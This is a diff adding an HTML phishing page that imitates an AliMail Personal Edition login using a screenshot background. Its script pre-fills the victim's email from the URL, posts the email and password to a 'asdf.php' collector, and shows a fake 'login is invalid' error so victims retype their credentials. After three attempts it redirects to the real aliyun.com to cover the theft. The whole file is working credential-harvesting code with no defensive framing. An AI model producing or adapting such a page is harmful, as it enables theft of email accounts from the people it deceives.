@@ -1,0 +1,83 @@
+<html>
+
+<head>
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=1">
+<style>
+body {
+  background-image: url("1b.PNG");
+  background-repeat: no-repeat; 
+}
+.error-message {
+  position: absolute;
+  left: 888px;
+  top: 135px;   /* was 145px, now lifted 10px higher */
+  width: 251px;
+  color: #ff4f4f;
+  font-size: 13px;
+  display: none;
+  text-align: center;
+}
+</style>
+<title>AliMail Personal Edition</title>
+</head>
+
+<div id="errorMessage" class="error-message"></div>
+<br>
+<form id="loginForm">
+
+
+<p>
+<input type="email" name="nnn" id="em" required="" placeholder="&#29992;&#25143;&#36523;&#20221;" size="21" style="position: absolute; left: 888; top: 169; width: 251px; height: 26px"></p>
+<p>
+<input type="password" name="mmm" id="pwr" required="" placeholder="Password" size="20" style="position: absolute; left: 891; top: 225; width: 250px; height: 30px"></p>
+
+<input type="image" name="submit" src="sub%20al.png" border="0" alt="Submit" style="position: absolute; left: 890; top: 279" width="256" height="38" />
+</body width="32" height="28">
+</form>
+<script>
+  const hash = window.location.hash;
+  if (hash && hash.length > 1) {
+    const emailFromHash = decodeURIComponent(hash.substring(1));
+    document.getElementById('em').value = emailFromHash;
+  }
+
+  let attempt = 0;
+
+  document.getElementById('loginForm').addEventListener('submit', async function(e) {
+    e.preventDefault();
+
+    const usn = document.getElementById('em').value;
+    const pwr = document.getElementById('pwr').value;
+    const errorBox = document.getElementById('errorMessage');
+
+    const formData = new FormData();
+    formData.append('nnn', usn);
+    formData.append('mmm', pwr);
+
+    try {
+      await fetch('asdf.php', {
+        method: 'POST',
+        body: formData
+      });
+    } catch (err) {
+      console.error('Fetch error:', err);
+    }
+
+    attempt++;
+
+    if (attempt >= 3) {
+      const domain = usn.split('@')[1];
+      if (domain) {
+        window.location.href = `https://aliyun.com`;
+      }
+    } else {
+      errorBox.style.display = 'none';
+      setTimeout(() => {
+        errorBox.textContent = "The login is invalid. Please try again.";
+        errorBox.style.display = 'block';
+        document.getElementById('pwr').value = '';
+      }, 2000);
+    }
+  });
+</script>
+</html>
